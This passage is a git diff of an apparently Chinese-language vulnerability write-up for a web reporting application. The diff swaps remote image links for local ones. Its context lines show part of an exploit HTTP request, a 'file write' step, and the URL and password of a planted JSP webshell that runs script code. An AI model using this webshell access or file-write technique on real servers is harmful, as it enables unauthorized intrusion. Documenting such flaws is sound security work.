@@ -26,7 +26,7 @@ Referer:http://192.168.174.152:8075/webroot/decision/login?origin=1dc5fbd4-27eb-
 Cookie: tenantId=default
 ```
 
-![image-20240725213005972](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407252130095.png)
+![image-20240725213005972](images/i14Zj202407252130095.png)
 
 ## 写文件
 
@@ -46,7 +46,7 @@ Connection: keep-alive
 
 `http://127.0.0.1:8080/webroot/aaa.jsp?a=javax.script.ScriptEngineManager` 密码 b 
 
-![image-20240725213111459](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407252131536.png)
+![image-20240725213111459](images/sjY7R202407252131536.png)
 
 
 
